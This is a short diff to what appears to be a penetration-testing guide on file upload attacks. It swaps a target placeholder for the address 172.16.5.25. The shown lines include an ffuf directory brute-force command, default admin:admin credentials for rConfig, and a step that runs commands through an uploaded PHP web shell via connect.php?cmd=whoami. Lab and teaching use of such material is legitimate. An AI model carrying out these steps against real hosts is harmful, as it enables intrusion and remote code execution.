@@ -23,7 +23,7 @@ Exploit file upload vulnerabilities in web applications to deploy and execute we
 
 ```bash
 # Directory brute-forcing to find upload endpoints or default panels
-ffuf -w /usr/share/wordlists/dirb/common.txt -u http://<TARGET>/FUZZ
+ffuf -w /usr/share/wordlists/dirb/common.txt -u http://172.16.5.25/FUZZ
 
 # Check for default credentials on known applications (e.g., rConfig)
 # Default: admin:admin
@@ -142,7 +142,7 @@ if(isset($_GET['cmd'])) {
 ```
 
 4. **Forward:** Forward the request twice to ensure processing completes.
-5. **Access:** Navigate to `http://<TARGET>/images/vendor/connect.php?cmd=whoami` in the browser.
+5. **Access:** Navigate to `http://172.16.5.25/images/vendor/connect.php?cmd=whoami` in the browser.
 
 ---
 
